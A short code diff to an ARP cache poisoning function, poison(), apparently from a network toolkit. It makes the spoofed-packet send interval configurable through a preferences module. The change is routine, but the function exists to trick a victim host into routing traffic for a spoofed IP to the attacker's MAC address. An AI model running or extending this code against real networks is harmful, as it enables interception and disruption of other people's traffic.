@@ -41,9 +41,15 @@ def iface_mac(iface):
 
 
 def poison(iface, victim_ip, victim_mac, spoof_ip, attacker_mac=None,
-           interval=2.0, count=0, dry_run=False, on_log=None):
+           interval=None, count=0, dry_run=False, on_log=None):
     """周期性告诉 victim：spoof_ip 在本机 MAC 上。count=0 表示直到 Ctrl-C。"""
     log = on_log or (lambda text, tag="info": None)
+    if interval is None:
+        try:
+            from oseasy_toolkit.features.preferences import timing
+            interval = timing.get("arp.send_s")
+        except Exception:            # noqa: BLE001
+            interval = 2.0
     if attacker_mac is None:
         attacker_mac = iface_mac(iface)
     frame = build_arp(mac_bytes(victim_mac), mac_bytes(attacker_mac),
